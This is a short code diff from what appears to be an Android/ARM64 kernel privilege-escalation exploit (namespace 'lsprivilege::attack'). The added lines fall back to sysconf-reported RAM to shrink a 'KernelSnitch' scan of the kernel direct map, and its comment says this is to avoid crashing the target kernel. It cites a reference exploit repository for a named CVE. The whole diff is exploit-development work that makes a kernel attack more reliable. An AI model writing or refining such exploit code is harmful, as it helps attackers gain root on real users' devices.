@@ -182,6 +182,24 @@ namespace lsprivilege::attack {
                             : 0;
         if (!ok || !dram || span < (1ULL << 30) || span < dram ||
             span >= kernel::DIRECT_MAP_END - kernel::DIRECT_MAP_BASE) {
+            /* No rooted iomem dump available. Fall back to sysconf DRAM
+             * detection to narrow the KernelSnitch scan window. Without
+             * this, the scan walks the full compiled DIRECT_MAP_END
+             * (256 GB on 6.x GKI), most of which is not backed by physical
+             * memory on devices with 4-8 GB RAM. On ARM64, accessing
+             * unmapped direct-map pages can cause a synchronous external
+             * abort, panicking the kernel. The reference repo
+             * (ghostlock-cve-2026-43499-4.19-k40) uses the same approach. */
+            if (dram >= (1ULL << 30)) {
+                uint64_t rounded = (dram + ((1ULL << 30) - 1)) & ~((1ULL << 30) - 1);
+                if (rounded > 0 && rounded < (kernel::DIRECT_MAP_END - kernel::DIRECT_MAP_BASE)) {
+                    kernel::g_direct_map_end = kernel::DIRECT_MAP_BASE + rounded;
+                    pr_info("iomem cache: no dump, using sysconf ram=%llu GB window_end=%016llx\n",
+                            (unsigned long long)(dram >> 30),
+                            (unsigned long long)kernel::g_direct_map_end);
+                    return;
+                }
+            }
             pr_info("iomem cache: no usable dump, keeping the built-in geometry\n");
             return;
         }
